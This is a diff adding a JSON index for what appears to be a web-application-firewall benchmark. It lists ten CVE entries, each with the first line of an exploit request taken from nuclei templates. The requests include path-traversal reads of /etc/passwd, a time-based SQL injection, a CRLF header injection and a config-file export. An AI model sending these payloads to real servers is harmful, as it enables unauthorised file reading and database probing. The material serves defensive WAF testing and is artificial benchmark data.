@@ -1,0 +1,82 @@
+[
+ {
+  "tech": "T2",
+  "slot": 3,
+  "id": "CVE-2021-39433",
+  "path": "/home/user/mal/waf-content-benchmark/nuclei-templates/http/cves/2021/CVE-2021-39433.yaml",
+  "request": "requests/T2_CVE-2021-39433.txt",
+  "first_line": "GET /CVE-2021-39433/download/index.php?file=../../../../../../../../../etc/passwd HTTP/1.1\r"
+ },
+ {
+  "tech": "T3",
+  "slot": 3,
+  "id": "CVE-2021-41569",
+  "path": "/home/user/mal/waf-content-benchmark/nuclei-templates/http/cves/2021/CVE-2021-41569.yaml",
+  "request": "requests/T3_CVE-2021-41569.txt",
+  "first_line": "GET /CVE-2021-41569/cgi-bin/broker?csftyp=classic,+ssfile1%3d/etc/passwd&_SERVICE=targetservice&_DEBUG=131&_PROGRAM=sample.webcsf1.sas&sysparm=test&_ENTRY=SAMPLIB.WEBSAMP.PRINT_TO_HTML.SOURCE&BG=%23FFFFFF&DATASET=targetdataset&_DEBUG=131&TEMPFILE=Unknown&style=a+tcolor%3dblue&_WEBOUT=test&bgtype=COLOR HTTP/1.1\r"
+ },
+ {
+  "tech": "T3",
+  "slot": 4,
+  "id": "CVE-2021-43287",
+  "path": "/home/user/mal/waf-content-benchmark/nuclei-templates/http/cves/2021/CVE-2021-43287.yaml",
+  "request": "requests/T3_CVE-2021-43287.txt",
+  "first_line": "GET /CVE-2021-43287/go/add-on/business-continuity/api/plugin?folderName=&pluginName=../../../etc/passwd HTTP/1.1\r"
+ },
+ {
+  "tech": "T3",
+  "slot": 5,
+  "id": "CVE-2021-43778",
+  "path": "/home/user/mal/waf-content-benchmark/nuclei-templates/http/cves/2021/CVE-2021-43778.yaml",
+  "request": "requests/T3_CVE-2021-43778.txt",
+  "first_line": "GET /CVE-2021-43778/glpi/plugins/barcode/front/send.php?file=../../../../../../../../etc/passwd HTTP/1.1\r"
+ },
+ {
+  "tech": "T3",
+  "slot": 6,
+  "id": "CVE-2021-4463",
+  "path": "/home/user/mal/waf-content-benchmark/nuclei-templates/http/cves/2021/CVE-2021-4463.yaml",
+  "request": "requests/T3_CVE-2021-4463.txt",
+  "first_line": "GET /CVE-2021-4463/api/downloads?fileName=../../../../../../../../etc/passwd HTTP/1.1\r"
+ },
+ {
+  "tech": "T4",
+  "slot": 3,
+  "id": "CVE-2021-46417",
+  "path": "/home/user/mal/waf-content-benchmark/nuclei-templates/http/cves/2021/CVE-2021-46417.yaml",
+  "request": "requests/T4_CVE-2021-46417.txt",
+  "first_line": "GET /CVE-2021-46417/cgi-bin/tsaupload.cgi?file_name=../../../../../..//etc/passwd&password= HTTP/1.1\r"
+ },
+ {
+  "tech": "T4",
+  "slot": 4,
+  "id": "CVE-2022-0342",
+  "path": "/home/user/mal/waf-content-benchmark/nuclei-templates/http/cves/2022/CVE-2022-0342.yaml",
+  "request": "requests/T4_CVE-2022-0342.txt",
+  "first_line": "GET /CVE-2022-0342/cgi-bin/export-cgi?category=config&arg0=startup-config.conf HTTP/1.1\r"
+ },
+ {
+  "tech": "T4",
+  "slot": 5,
+  "id": "CVE-2022-0592",
+  "path": "/home/user/mal/waf-content-benchmark/nuclei-templates/http/cves/2022/CVE-2022-0592.yaml",
+  "request": "requests/T4_CVE-2022-0592.txt",
+  "first_line": "GET /CVE-2022-0592/wp-json/mapsvg/v1/maps/2?id=1%27%20AND%20(SELECT%2042%20FROM%20(SELECT(SLEEP(6)))b)--+ HTTP/1.1\r"
+ },
+ {
+  "tech": "T4",
+  "slot": 6,
+  "id": "CVE-2022-0666",
+  "path": "/home/user/mal/waf-content-benchmark/nuclei-templates/http/cves/2022/CVE-2022-0666.yaml",
+  "request": "requests/T4_CVE-2022-0666.txt",
+  "first_line": "GET /CVE-2022-0666/api/logout?redirect_to=%0d%0aSet-Cookie:crlfinjection=1; HTTP/1.1\r"
+ },
+ {
+  "tech": "T5",
+  "slot": 3,
+  "id": "CVE-2021-32820",
+  "path": "/home/user/mal/waf-content-benchmark/nuclei-templates/http/cves/2021/CVE-2021-32820.yaml",
+  "request": "requests/T5_CVE-2021-32820.txt",
+  "first_line": "GET /CVE-2021-32820/?layout=/etc/passwd HTTP/1.1\r"
+ }
+]
